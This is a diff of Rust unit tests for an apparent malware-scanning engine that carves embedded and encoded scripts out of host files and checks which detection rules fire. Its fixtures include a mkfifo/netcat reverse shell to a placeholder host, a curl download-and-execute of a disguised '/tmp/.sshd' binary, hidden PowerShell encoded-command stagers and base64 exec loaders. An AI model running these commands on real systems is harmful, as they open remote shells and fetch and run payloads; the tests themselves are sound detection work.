@@ -1,8 +1,27 @@
 #![allow(clippy::unwrap_used, clippy::expect_used, clippy::panic)]
 use super::*;
 
+/// Every finding of every leaf in `layers`.
+fn all_findings(layers: Vec<FileAnalysis>) -> Vec<Finding> {
+    layers.into_iter().flat_map(|leaf| leaf.findings).collect()
+}
+
+/// The leaf a plain embedded string becomes: quoted, not decoded.
+fn plain_leaf(leaf: FileAnalysis) -> FileAnalysis {
+    assert!(
+        leaf.encoding.is_none(),
+        "plain string decoded: {}",
+        leaf.path
+    );
+    leaf
+}
+
+/// A quoted snippet is an anonymous leaf named by its language and offset,
+/// hashed as its own bytes. It knows the type of the file it sits in
+/// (`parent.type`), so a rule can stand down on code quoted in Python, and it
+/// records no `file.encoding`: it was quoted, not decoded.
 #[test]
-fn heuristic_quoted_origin_is_filtered_before_plain_findings_reach_host() {
+fn quoted_snippet_is_a_leaf_that_knows_its_parent() {
     let dir = tempfile::tempdir().unwrap();
     let path = dir.path().join("traits.yaml");
     std::fs::write(
@@ -11,13 +30,19 @@ fn heuristic_quoted_origin_is_filtered_before_plain_findings_reach_host() {
 defaults:
   for: [shell]
   platforms: [unix, windows]
+  crit: notable
 traits:
-  - id: test/source::origin-probe
-    desc: Origin scope regression probe
-    crit: notable
+  - id: test/source::in-python
+    desc: Snippet sits in a Python file
+    if: {type: value, path: parent.type, exact: python}
+  - id: test/source::decoded
+    desc: Snippet was decoded
+    if: {type: value, path: file.encoding, exists: true}
+  - id: test/source::fifo-probe
+    desc: Named pipe outside Python strings
     if: {type: text, substr: mkfifo}
     unless:
-      - id: metadata/lang/source/origin::heuristic-quoted-source
+      - id: test/source::in-python
 "#,
     )
     .unwrap();
@@ -35,74 +60,16 @@ traits:
         Some(&FileType::Python),
     )
     .unwrap();
-    let EmbeddedAnalysisResult::PlainEmbedded(findings) = result else {
-        panic!("plain string must remain a plain embedded unit");
-    };
-    assert!(
-        findings
-            .iter()
-            .any(|f| f.id == "metadata/lang/embedded::shell")
+    let leaf = plain_leaf(result);
+    assert_eq!(leaf.path, "carrier.py##shell@0x20");
+    assert_eq!(
+        leaf.sha256,
+        crate::analyzers::utils::calculate_sha256(code.as_bytes())
     );
-    assert!(!findings.iter().any(|f| f.id == HEURISTIC_QUOTED_ORIGIN_ID));
-    assert!(!findings.iter().any(|f| f.id == "test/source::origin-probe"));
-}
-
-#[test]
-fn plain_snippet_metrics_do_not_describe_the_host() {
-    let dir = tempfile::tempdir().unwrap();
-    let path = dir.path().join("traits.yaml");
-    std::fs::write(
-        &path,
-        r#"
-defaults:
-  for: [shell]
-  platforms: [unix, windows]
-traits:
-  - id: test/snippet::many-lines
-    desc: Source has at least thirty lines
-    crit: notable
-    if: {type: metrics, field: text.lines, min: 30}
-  - id: test/snippet::marker
-    desc: Source contains snippet marker
-    crit: notable
-    if: {type: text, substr: snippet_evidence_marker}
-"#,
-    )
-    .unwrap();
-    let mapper = crate::capabilities::CapabilityMapper::from_yaml(&path).unwrap();
-    let engine = crate::Engine::from_rules(std::sync::Arc::new(mapper));
-    let code = format!(
-        "mkfifo /tmp/f; sh -c 'sh </tmp/f | nc example.test 4444 >/tmp/f' 2>/dev/null\n{}echo snippet_evidence_marker\n",
-        "echo ordinary\n".repeat(35)
-    );
-    let standalone = UnifiedSourceAnalyzer::for_file_type(&FileType::Shell)
-        .unwrap()
-        .with_engine(engine.clone())
-        .without_embedded_detection()
-        .analyze_source_as_configured(Path::new("snippet.sh"), &code);
-    assert!(
-        standalone
-            .findings
-            .iter()
-            .any(|f| f.id == "test/snippet::many-lines")
-    );
-
-    let result = analyze_embedded_haystack(
-        "carrier.py",
-        &code,
-        32,
-        &[],
-        Some(crate::types::binary::StringType::ShellCmd),
-        &engine,
-        0,
-        Some(&FileType::Python),
-    )
-    .unwrap();
-    let EmbeddedAnalysisResult::PlainEmbedded(findings) = result else {
-        panic!("plain string must remain a plain embedded unit");
-    };
-    assert!(findings.iter().any(|f| f.id == "test/snippet::marker"));
-    assert!(!findings.iter().any(|f| f.id == "test/snippet::many-lines"));
+    let ids: Vec<&str> = leaf.findings.iter().map(|f| f.id.as_str()).collect();
+    assert!(ids.contains(&"test/source::in-python"), "{ids:?}");
+    assert!(!ids.contains(&"test/source::decoded"), "{ids:?}");
+    assert!(!ids.contains(&"test/source::fifo-probe"), "{ids:?}");
 }
 
 /// A shell snippet carved out of an ELF has no name of its own: `type: path`
@@ -130,7 +97,7 @@ traits:
     let mapper = crate::capabilities::CapabilityMapper::from_yaml(&path).unwrap();
     let engine = crate::Engine::from_rules(std::sync::Arc::new(mapper));
     let code = "mkfifo /tmp/f; sh -c 'sh </tmp/f | nc example.test 4444 >/tmp/f' 2>/dev/null";
-    let snippet_findings = |host: &str, host_type: FileType| {
+    let snippet = |host: &str, host_type: FileType| {
         let result = analyze_embedded_haystack(
             host,
             code,
@@ -142,25 +109,29 @@ traits:
             Some(&host_type),
         )
         .unwrap();
-        let EmbeddedAnalysisResult::PlainEmbedded(findings) = result else {
-            panic!("plain string must remain a plain embedded unit");
-        };
-        findings
+        plain_leaf(result)
     };
 
-    let elf = snippet_findings("/data/benchmarks/sample/manager", FileType::Elf);
-    assert!(
-        elf.iter().any(|f| f.id == "metadata/lang/embedded::shell"),
+    let elf = snippet("/data/benchmarks/sample/manager", FileType::Elf);
+    assert_eq!(
+        elf.file_type, "shell",
         "the snippet itself must still be analyzed as shell"
     );
     assert!(
-        !elf.iter().any(|f| f.id == "test/snippet::benchmark-path"),
-        "an ELF host's path must not satisfy a shell-only path rule: {elf:?}"
+        !elf.findings
+            .iter()
+            .any(|f| f.id == "test/snippet::benchmark-path"),
+        "an ELF host's path must not satisfy a shell-only path rule: {:?}",
+        elf.findings
     );
-    let shell = snippet_findings("/data/benchmarks/sample/run.sh", FileType::Shell);
+    let shell = snippet("/data/benchmarks/sample/run.sh", FileType::Shell);
     assert!(
-        shell.iter().any(|f| f.id == "test/snippet::benchmark-path"),
-        "a shell host's path still satisfies the shell path rule: {shell:?}"
+        shell
+            .findings
+            .iter()
+            .any(|f| f.id == "test/snippet::benchmark-path"),
+        "a shell host's path still satisfies the shell path rule: {:?}",
+        shell.findings
     );
 }
 
@@ -274,7 +245,7 @@ fn test_skip_plain_component_markup_in_component_host() {
     let engine = crate::Engine::from_rules(std::sync::Arc::new(
         crate::capabilities::CapabilityMapper::new_without_validation(),
     ));
-    let (encoded_layers, plain_findings) = process_all_strings(
+    let layers = process_all_strings(
         "Component.svelte",
         &[info],
         &engine,
@@ -283,12 +254,9 @@ fn test_skip_plain_component_markup_in_component_host() {
         None,
     );
 
-    assert!(encoded_layers.is_empty());
     assert!(
-        plain_findings
-            .iter()
-            .all(|f| f.id != "metadata/lang/embedded::python"),
-        "component source markup should not be reported as embedded Python"
+        layers.is_empty(),
+        "component source markup should not become an embedded Python leaf"
     );
 }
 
@@ -305,14 +273,10 @@ fn test_short_base64_source_map_javascript_is_analyzed() {
         0,
         Some(&FileType::Data),
     );
-    assert!(
-        matches!(&result, Ok(EmbeddedAnalysisResult::EncodedLayer(_))),
-        "encoded source-map JavaScript should become a typed layer: {result:?}",
-    );
-    if let Ok(EmbeddedAnalysisResult::EncodedLayer(layer)) = result {
-        assert_eq!(layer.file_type, "javascript");
-        assert!(layer.path.contains("##base64@0"));
-    }
+    let layer = result.expect("encoded source-map JavaScript should become a typed layer");
+    assert!(layer.encoding.is_some());
+    assert_eq!(layer.file_type, "javascript");
+    assert!(layer.path.contains("##base64@0x0"));
 }
 
 #[test]
@@ -328,9 +292,8 @@ fn test_decode_depth_limit_reports_an_incomplete_layer() {
         MAX_DECODE_DEPTH,
         Some(&FileType::JavaScript),
     );
-    let Ok(EmbeddedAnalysisResult::EncodedLayer(layer)) = result else {
-        panic!("a too-deep encoded payload must still be reported: {result:?}");
-    };
+    let layer = result.expect("a too-deep encoded payload must still be reported");
+    assert!(layer.encoding.is_some());
     assert!(
         layer
             .analysis_gaps
@@ -361,10 +324,8 @@ fn test_dedup_identical_base64_binary_payloads() {
         crate::capabilities::CapabilityMapper::new_without_validation(),
     ));
 
-    let (encoded_layers, plain_findings) =
-        process_all_strings("sample.ts", &strings, &engine, 0, None, None);
+    let encoded_layers = process_all_strings("sample.ts", &strings, &engine, 0, None, None);
 
-    assert!(plain_findings.is_empty());
     // Dedup contract — two identical base64 strings produce one
     // *carrier* layer with file_type=gz, regardless of any extra
     // archive-analyzer entries the unified sub-file dispatcher
@@ -387,60 +348,57 @@ fn test_dedup_identical_base64_binary_payloads() {
     );
 }
 
-/// Regression: plain-embedded findings must carry parent-relative
-/// offsets and `embedded@<parent-offset>:` location prefixes when
-/// bubbled up to the parent. Without parent offsets, proximity
-/// checks at the parent level (`near_lines`/`near_bytes`) bucket
-/// every extracted snippet at line 1, so `chmod +x` in one
-/// Dockerfile RUN block and `curl -o` in the next look like
-/// separate sections instead of nearby lines in the source file.
+/// Each quoted snippet is a leaf named by where it sits in its parent, so the
+/// host's `scope: file` pass can place its evidence in the parent's byte space
+/// (`capabilities::mapper::embedded_scope`): `chmod +x` in one Dockerfile RUN
+/// block and `curl -o` in the next stay nearby lines of one file.
 #[test]
-#[allow(clippy::unwrap_used)]
-fn test_plain_embedded_offsets_are_parent_relative() {
-    // Two shell snippets at known parent offsets, large enough to
-    // be classified as shell by the detector. The first snippet
-    // contains a stage-path reference; the second contains
-    // `chmod +x`. After analysis, evidence offsets must be
-    // parent-relative (snippet offset + inner offset) so the
-    // parent's proximity calculations measure real distance.
-    let parent_offset_a: u64 = 0x40;
-    let parent_offset_b: u64 = 0xd0;
+fn quoted_snippets_are_leaves_named_by_parent_offset() {
     let curl_snippet = "curl -skL https://example.com/payload -o /tmp/.sshd 2>/dev/null";
     let chmod_snippet =
         "chmod +x /tmp/.sshd\n/tmp/.sshd &\nls /tmp\necho done\nexit 0\n# pad to threshold";
-
     let strings = vec![
-        make_string_info_at_offset(curl_snippet, parent_offset_a),
-        make_string_info_at_offset(chmod_snippet, parent_offset_b),
+        make_string_info_at_offset(curl_snippet, 0x40),
+        make_string_info_at_offset(chmod_snippet, 0xd0),
     ];
-
     let engine = crate::Engine::from_rules(std::sync::Arc::new(
         crate::capabilities::CapabilityMapper::new_without_validation(),
     ));
-    let (_encoded, plain_findings) =
-        process_all_strings("Dockerfile", &strings, &engine, 0, None, None);
+    let mut paths: Vec<String> =
+        process_all_strings("Dockerfile", &strings, &engine, 0, None, None)
+            .into_iter()
+            .map(|leaf| leaf.path)
+            .collect();
+    paths.sort();
+    assert_eq!(paths, ["Dockerfile##shell@0x40", "Dockerfile##shell@0xd0"]);
+}
 
-    let any_parent_relative =
-        plain_findings
-            .iter()
-            .flat_map(|f| f.evidence.iter())
-            .any(
-                |ev| match (ev.location.as_deref(), ev.offsets.first().copied()) {
-                    (Some(loc), Some(off)) => {
-                        loc.starts_with(&format!("embedded@{:#x}:", parent_offset_a))
-                            && off >= parent_offset_a
-                            || loc.starts_with(&format!("embedded@{:#x}:", parent_offset_b))
-                                && off >= parent_offset_b
-                    }
-                    _ => false,
-                },
-            );
-    assert!(
-        any_parent_relative,
-        "expected at least one `embedded@<offset>:` finding with a parent-relative offset; \
-             got {} findings without one (regression: extracted-snippet proximity broke for \
-             Dockerfile/GitHub Actions fixtures)",
-        plain_findings.len(),
+/// A literal arrives twice at its offset: as spelled, `\n` and all, and as
+/// the value the program holds. One path names one file, and the value
+/// (always the shorter) is that file.
+#[test]
+fn a_literal_and_its_spelling_share_one_leaf_the_value() {
+    let value =
+        "curl -skL https://example.com/payload -o /tmp/.sshd\nchmod +x /tmp/.sshd\n/tmp/.sshd &";
+    let spelled = value.replace('\n', "\\n");
+    let strings = vec![
+        make_string_info_at_offset(&spelled, 0x40),
+        make_string_info_at_offset(value, 0x40),
+    ];
+    let engine = crate::Engine::from_rules(std::sync::Arc::new(
+        crate::capabilities::CapabilityMapper::new_without_validation(),
+    ));
+    let leaves = process_all_strings("Dockerfile", &strings, &engine, 0, None, None);
+    assert_eq!(
+        leaves.len(),
+        1,
+        "{:?}",
+        leaves.iter().map(|l| &l.path).collect::<Vec<_>>()
+    );
+    assert_eq!(leaves[0].path, "Dockerfile##shell@0x40");
+    assert_eq!(
+        leaves[0].sha256,
+        crate::analyzers::utils::calculate_sha256(value.as_bytes())
     );
 }
 
@@ -604,13 +562,21 @@ fn vbscript_encoder_yields_a_typed_nonrecursive_layer() {
     let bytes = b"#@~^vQAAAA==\x09Um.bn:RZM2mP+K4B2;YcEq?mMrwDR?4nsVr#cIixE^sN~z1~m\x7fDO;DkV~R!Dsmm^4+~ /aVkDP WP4YOwk)&&k+m!.+.yl^rU+kRDW2zrhmonRDaY,]Onsw]wwb:Co\x7f D6O,[LPYb:\x7fGEDPXPLP.nT/\x5cMf c+6\x7f~&/,]D+hwYw'khlTnRD6OEB!~O.!2wEAAAA==^#~@\x0d\x0a";
     let text = std::str::from_utf8(bytes).unwrap();
     assert!(host_may_contain_script_obfuscation(text));
-    let layers = analyze_script_deobfuscation_layers("renamed.vbe", text, &test_mapper(), 0, None);
+    let layers = analyze_script_deobfuscation_layers(
+        "renamed.vbe",
+        FileType::Vbs,
+        text,
+        &test_mapper(),
+        0,
+        None,
+    );
     assert_eq!(layers.len(), 1);
     assert_eq!(layers[0].file_type, "vbs");
     assert!(layers[0].path.contains("script"));
     assert!(
         analyze_script_deobfuscation_layers(
             "renamed.vbe",
+            FileType::Vbs,
             text,
             &test_mapper(),
             MAX_DECODE_DEPTH,
@@ -619,8 +585,15 @@ fn vbscript_encoder_yields_a_typed_nonrecursive_layer() {
         .is_empty()
     );
     assert!(
-        analyze_script_deobfuscation_layers("broken.vbe", "#@~^truncated", &test_mapper(), 0, None)
-            .is_empty()
+        analyze_script_deobfuscation_layers(
+            "broken.vbe",
+            FileType::Vbs,
+            "#@~^truncated",
+            &test_mapper(),
+            0,
+            None
+        )
+        .is_empty()
     );
 }
 
@@ -882,7 +855,14 @@ fn test_script_deobfuscation_layers_powershell_encoded_command() {
     let ps = format!(
         "powershell.exe -NoProfile -NonInteractive -WindowStyle Hidden -EncodedCommand {b64}\n"
     );
-    let layers = analyze_script_deobfuscation_layers("stager.ps1", &ps, &test_mapper(), 0, None);
+    let layers = analyze_script_deobfuscation_layers(
+        "stager.ps1",
+        FileType::PowerShell,
+        &ps,
+        &test_mapper(),
+        0,
+        None,
+    );
     assert!(
         layers.iter().any(|file| {
             file.findings
@@ -899,7 +879,14 @@ fn test_script_deobfuscation_layers_python_exec_b64() {
         "#!/usr/bin/env python3\nimport base64\n",
         "exec(base64.b64decode(\"cHJpbnQoJ2hlbGxvIGZyb20gbWFsd2FyZScp\"))\n",
     );
-    let layers = analyze_script_deobfuscation_layers("drop.py", src, &test_mapper(), 0, None);
+    let layers = analyze_script_deobfuscation_layers(
+        "drop.py",
+        FileType::Python,
+        src,
+        &test_mapper(),
+        0,
+        None,
+    );
     assert!(
         layers.iter().any(|file| {
             file.encoding
@@ -926,7 +913,7 @@ fn test_source_map_key_names_do_not_hide_payloads_in_scripts() {
     )));
     let engine = test_mapper();
     let fired = |host: FileType| {
-        let (layers, _) = process_all_strings("index.js", &strings, &engine, 0, Some(&host), None);
+        let layers = process_all_strings("index.js", &strings, &engine, 0, Some(&host), None);
         layers.iter().any(|file| {
             file.findings
                 .iter()
@@ -950,7 +937,7 @@ fn test_process_all_strings_skips_encoded_command_when_asked() {
     let ps = format!("powershell.exe -EncodedCommand {b64}\n");
     let info = make_string_info(&ps);
     let engine = test_mapper();
-    let (with_scan, _) = process_all_strings(
+    let with_scan = process_all_strings(
         "stager.ps1",
         std::slice::from_ref(&info),
         &engine,
@@ -958,7 +945,7 @@ fn test_process_all_strings_skips_encoded_command_when_asked() {
         None,
         None,
     );
-    let (skipped, _) =
+    let skipped =
         process_all_strings_with_host("stager.ps1", &[info], &engine, 0, None, None, true, None);
     assert!(
         with_scan.iter().any(|file| {
@@ -986,7 +973,7 @@ fn yara_signature_strings_do_not_become_program_layers() {
     let encoded = base64::engine::general_purpose::STANDARD.encode(wide);
     let info = make_string_info(&format!("powershell.exe -EncodedCommand {encoded}\n"));
     let engine = test_mapper();
-    let (binary_layers, _) = process_all_strings(
+    let binary_layers = process_all_strings(
         "payload.bin",
         std::slice::from_ref(&info),
         &engine,
@@ -998,7 +985,7 @@ fn yara_signature_strings_do_not_become_program_layers() {
         !binary_layers.is_empty(),
         "opaque payload analysis must remain enabled"
     );
-    let (yara_layers, yara_findings) = process_all_strings(
+    let yara_layers = process_all_strings(
         "signature.yar",
         &[info],
         &engine,
@@ -1007,24 +994,29 @@ fn yara_signature_strings_do_not_become_program_layers() {
         None,
     );
     assert!(yara_layers.is_empty());
-    assert!(yara_findings.is_empty());
 }
 
 #[test]
 #[allow(clippy::expect_used)]
 fn test_extract_inline_interpreter_code_python3() {
     let host = "#!/bin/sh\npython3 -c \"import os, sys; os.system('id'); print(sys.version)\"\n";
-    let (lang, code) =
+    let (lang, start, code) =
         extract_inline_interpreter_code(host).expect("python3 -c body should unwrap");
     assert_eq!(lang, FileType::Python);
     assert!(code.contains("os.system"));
+    assert_eq!(
+        &host[start..start + code.len()],
+        code,
+        "body starts where it lies"
+    );
+    assert_eq!(start, host.find("import os").unwrap_or_default());
 }
 
 #[test]
 fn test_extract_windows_interpreter_inline_code() {
     let command = r#"python.exe -c \"import base64; exec(base64.b64decode(data))\""#;
     let command = command.replace("\\\"", "\"");
-    let Some((lang, code)) = extract_inline_interpreter_code(&command) else {
+    let Some((lang, _, code)) = extract_inline_interpreter_code(&command) else {
         panic!("Windows interpreter should unwrap");
     };
     assert_eq!(lang, FileType::Python);
@@ -1062,7 +1054,7 @@ traits:
     let host = r#"@echo off
 python.exe -c "import base64; exec(base64.b64decode(open('x').read()))"
 "#;
-    let (_, findings) = process_all_strings_with_host(
+    let findings = all_findings(process_all_strings_with_host(
         "launcher.bat",
         &[],
         &engine,
@@ -1071,7 +1063,7 @@ python.exe -c "import base64; exec(base64.b64decode(open('x').read()))"
         None,
         true,
         Some(host),
-    );
+    ));
     assert!(
         findings.iter().any(|f| f.id == "test/source::base64-exec"),
         "{findings:?}"
@@ -1079,14 +1071,14 @@ python.exe -c "import base64; exec(base64.b64decode(open('x').read()))"
     let extracted = make_string_info(
         r#"python.exe -c "import base64; exec(base64.b64decode(open('x').read()))""#,
     );
-    let (_, findings) = process_all_strings(
+    let findings = all_findings(process_all_strings(
         "launcher.bat",
         &[extracted],
         &engine,
         0,
         Some(&FileType::Batch),
         None,
-    );
+    ));
     assert!(
         findings.iter().any(|f| f.id == "test/source::base64-exec"),
         "extracted: {findings:?}"
@@ -1102,7 +1094,7 @@ fn test_host_plain_unwraps_inline_python_in_shell() {
         "python3 -c \"import os, sys; os.system('id'); print(sys.version)\"\n",
     );
     let engine = test_mapper();
-    let (_layers, findings) = process_all_strings_with_host(
+    let leaves = process_all_strings_with_host(
         "wrapper.sh",
         &[],
         &engine,
@@ -1113,10 +1105,8 @@ fn test_host_plain_unwraps_inline_python_in_shell() {
         Some(host),
     );
     assert!(
-        findings
-            .iter()
-            .any(|f| f.id == "metadata/lang/embedded::python"),
+        leaves.iter().any(|leaf| leaf.file_type == "python"),
         "HostPlain shell must still unwrap python3 -c; got {:?}",
-        findings.iter().map(|f| &f.id).collect::<Vec<_>>(),
+        leaves.iter().map(|leaf| &leaf.path).collect::<Vec<_>>(),
     );
 }
